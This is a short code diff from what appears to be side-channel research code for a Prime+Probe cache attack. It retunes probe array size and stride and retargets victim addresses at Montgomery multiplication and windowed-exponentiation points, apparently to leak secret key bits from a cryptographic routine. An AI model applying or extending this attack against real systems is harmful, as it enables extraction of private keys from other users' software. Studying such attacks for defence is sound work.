@@ -25,7 +25,7 @@ struct QuietCacheAccess{
 volatile bool ready=false;
 volatile bool finish=false;
 void main_attack();
-std::array<QuietCacheAccess<PpSynResult_t>,600000> array;//700000
+std::array<QuietCacheAccess<PpSynResult_t>,800000> array;//700000
 PpVictim_t* vic1,*vic2;
 PpVictim_t* vic3;
 PpVictim_t* vic4;
@@ -57,9 +57,9 @@ int main(int argc, char* argv[]) {
    ta=PpTask_init(&ci);
    ta->aberrant_ct=300;
    //PpTask_t* ta=PpTask_init(&ci,0x60624C0,PP_VICTIM_PHYS);
-   vic1=PpVictim_init(0x6061b40,PP_VICTIM_PHYS);
-   vic2=PpVictim_init(0x6062440,PP_VICTIM_PHYS);
-   vic3=PpVictim_init(0x6062540,PP_VICTIM_PHYS);//
+   vic1=PpVictim_init(0x6062740,PP_VICTIM_PHYS);//start of mont mul
+   vic2=PpVictim_init(0x6063080,PP_VICTIM_PHYS);//before the continue when skipping zero (start of window)
+   vic3=PpVictim_init(0x6063180,PP_VICTIM_PHYS);//after the window computing (during the Wbits dependant multiplication) (end of window)
    //montmut 0x6061ba4(0x6061b80) -> 0x6061c50 (0x6061c40) -> 0x6061c24 (0x6061c00) 
    //vic4=PpVictim_init(0x6062400,PP_VICTIM_PHYS);
    
@@ -83,7 +83,7 @@ int main(int argc, char* argv[]) {
         auto& a=array[i];
         auto& ap=a();
         ap.victim_addr=0xdeadbeef;
-        i+=10;
+        i+=2000;
         if(i>=array.size())i=0;
     };
 
